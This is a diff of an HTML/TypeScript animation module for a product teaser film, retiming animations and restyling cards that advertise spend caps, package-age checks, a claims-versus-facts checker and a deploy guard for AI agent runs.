 
-          <div style="display:grid;grid-template-columns:1.18fr 0.96fr 0.96fr 1.06fr 0.84fr;gap:16px;flex:1;margin-top:16px;">
-            <div id="s-e1" class="st-card-ok" style="padding:18px 20px;display:flex;flex-direction:column;justify-content:space-between;">
+          <div style="display:grid;grid-template-columns:1.18fr 0.96fr 0.96fr 1.04fr 0.86fr;gap:16px;flex:1;">
+            <div id="s-e1" class="st-card-ok" style="padding:18px 20px;display:flex;flex-direction:column;justify-content:flex-start;gap:14px;">
               <div style="display:flex;justify-content:space-between;align-items:baseline;">
                 <span style="font-size:21px;font-weight:600;">Spend cap</span>
                 <span id="s-spend" class="st-mono" style="font-size:20px;font-weight:600;color:var(--st-ok);">$0.00</span>
@@ -1453,30 +1334,26 @@ export const teaserFilm: FilmModule = {
               <div style="height:10px;border-radius:999px;background:var(--st-svg-bar-track);overflow:hidden;">
                 <div id="s-spend-bar" style="height:100%;width:100%;transform-origin:0 50%;transform:scaleX(0);background:linear-gradient(90deg,var(--st-ok-bright),var(--st-accent));border-radius:999px;"></div>
               </div>
-              <div style="font-size:19px;color:var(--st-muted);">Auto-pauses at $25/day</div>
+              <span class="st-mono" style="font-size:18px;color:var(--st-muted);">/ $25</span>
             </div>
 
-            <div id="s-e2" class="st-well" style="padding:18px 18px;display:flex;flex-direction:column;justify-content:space-between;">
-              <span style="font-size:21px;font-weight:600;">Package-age</span>
-              <span class="st-mono" style="font-size:22px;font-weight:600;color:var(--st-info);">7-day min</span>
-              <span style="font-size:19px;color:var(--st-muted);">Holds fresh releases</span>
+            <div id="s-e2" class="st-well" style="padding:18px 18px;display:flex;flex-direction:column;justify-content:flex-start;gap:14px;">
+              <span style="font-size:21px;font-weight:600;">Package age</span>
+              <span class="st-mono" style="font-size:24px;font-weight:600;color:var(--st-info);">7d min</span>
             </div>
 
-            <div id="s-e3" class="st-well" style="padding:18px 18px;display:flex;flex-direction:column;justify-content:space-between;">
-              <span style="font-size:21px;font-weight:600;">Said vs. Done</span>
-              <span class="st-mono" style="font-size:20px;font-weight:600;color:var(--st-violet);">opinions only</span>
-              <span style="font-size:19px;color:var(--st-muted);">Flags silent edits</span>
+            <div id="s-e3" class="st-well" style="padding:18px 18px;display:flex;flex-direction:column;justify-content:flex-start;gap:14px;">
+              <span style="font-size:21px;font-weight:600;">Claims vs. facts</span>
+              <span class="st-mono" style="font-size:22px;font-weight:600;color:var(--st-violet);">opinions</span>
             </div>
 
-            <div id="s-e4" class="st-well" style="padding:18px 18px;display:flex;flex-direction:column;justify-content:space-between;">
-              <span style="font-size:21px;font-weight:600;">Deploy &amp; tx guard</span>
-              <span class="st-mono" style="font-size:20px;font-weight:600;color:var(--st-accent-hi);">simulate + hold</span>
-              <span style="font-size:19px;color:var(--st-muted);">Waits for your yes</span>
+            <div id="s-e4" class="st-well" style="padding:18px 18px;display:flex;flex-direction:column;justify-content:flex-start;gap:14px;">
+              <span style="font-size:21px;font-weight:600;">Deploy guard</span>
+              <span class="st-mono" style="font-size:22px;font-weight:600;color:var(--st-accent-hi);">hold</span>
             </div>
 
-            <div id="s-e5" style="border-radius:12px;border:2px dashed var(--st-accent-border);background:var(--st-accent-wash);padding:18px 16px;display:flex;flex-direction:column;justify-content:center;align-items:center;text-align:center;gap:8px;">
+            <div id="s-e5" style="border-radius:12px;border:2px dashed var(--st-accent-border);background:var(--st-accent-wash);padding:18px 16px;display:flex;flex-direction:column;justify-content:center;align-items:center;text-align:center;">
               <span class="st-mono" style="font-size:21px;font-weight:600;color:var(--st-accent-hi);">+ Your own</span>
-              <span style="font-size:19px;color:var(--st-muted);">Test on past runs first</span>
             </div>
           </div>
         </div>
@@ -1510,23 +1387,23 @@ export const teaserFilm: FilmModule = {
         E.setStrokeDraw(trunkOk, 560, E.P(lt, l0 + 0.3, 1.2, E.easeOutCubic));
 
         // Rewind arc sweeps right on "rewind a whole computer — files and conversation — in one click"
-        const rwP = E.P(lt, l0 + 3.2, 1.2, E.easeOutQuint);
+        const rwP = E.P(lt, l0 + 2.8, 1.1, E.easeOutQuint);
         E.setStrokeDraw(rwArc, 380, rwP);
-        E.setOp(rwArrow, E.P(lt, l0 + 4.1, 0.3, E.easeOutQuart));
-        E.reveal(rwLbl, lt, l0 + 3.5, { y: 10, dur: 0.45 });
+        E.setOp(rwArrow, E.P(lt, l0 + 3.6, 0.28, E.easeOutQuart));
+        E.reveal(rwLbl, lt, l0 + 3.1, { y: 10, dur: 0.42 });
 
-        // Parallel forks sprout right on "or fork it into parallel runs"
-        const fA = E.P(lt, l0 + 7.8, 1.15, E.easeOutQuint);
-        const fB = E.P(lt, l0 + 8.35, 1.15, E.easeOutQuint);
-        E.setStrokeDraw(forkA, 1120, fA);
-        E.reveal(forkACard, lt, l0 + 8.35, { x: 18, y: 0, dur: 0.45 });
-        E.setStrokeDraw(forkB, 1120, fB);
-        E.reveal(forkBCard, lt, l0 + 8.9, { x: 18, y: 0, dur: 0.45 });
+        // Parallel forks sprout right on "Or fork it into parallel runs."
+        const fA = E.P(lt, l0 + 6.6, 0.85, E.easeOutQuint);
+        const fB = E.P(lt, l0 + 7.05, 0.85, E.easeOutQuint);
+        E.setStrokeDraw(forkA, 640, fA);
+        E.reveal(forkACard, lt, l0 + 7.15, { x: -12, y: 0, dur: 0.4 });
+        E.setStrokeDraw(forkB, 640, fB);
+        E.reveal(forkBCard, lt, l0 + 7.6, { x: -12, y: 0, dur: 0.4 });
 
-        // Composable extensions pop in right on l1 ("Layer on spend caps and guards...")
-        E.reveal(ext, lt, l1 - 0.15, { y: 20, dur: 0.5 });
-        exts.forEach((el, idx) => E.reveal(el, lt, l1 + 0.15 + idx * 0.32, { y: 14, dur: 0.42 }));
-        const sp = E.P(lt, l1 + 0.3, 2.2, E.easeOutCubic);
+        // Composable extensions pop in right on l1 ("Add spend caps, package-age checks, and your own guards...")
+        E.reveal(ext, lt, l1 - 0.15, { y: 20, dur: 0.46 });
+        exts.forEach((el, idx) => E.reveal(el, lt, l1 + 0.1 + idx * 0.28, { y: 14, dur: 0.4 }));
+        const sp = E.P(lt, l1 + 0.2, 2.0, E.easeOutCubic);
         E.setText(spend, `$${(sp * 18.4).toFixed(2)}`);
         E.setTf(spendBar, `scaleX(${(sp * 0.736).toFixed(4)})`);
       };
